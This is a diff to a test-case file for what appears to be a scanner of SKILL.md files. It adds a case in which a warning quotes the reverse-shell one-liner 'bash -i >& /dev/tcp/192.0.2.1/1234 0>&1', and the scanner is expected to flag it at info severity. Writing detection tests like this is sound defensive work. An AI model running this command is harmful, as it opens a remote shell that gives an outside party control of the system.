@@ -28,7 +28,13 @@ export default [
   {
     name: "a warning against a reverse shell",
     path: "SKILL.md",
-    content: entry("Never run `bash -i >& /dev/tcp/…`."),
-    silent: "info",
+    content: entry("Never run `bash -i >& /dev/tcp/192.0.2.1/1234 0>&1`."),
+    fire: [
+      {
+        severity: "info",
+        line: 5,
+        detail: "bash -i >& /dev/tcp/192.0.2.1/1234 (in a warning)",
+      },
+    ],
   },
 ] satisfies Case[];
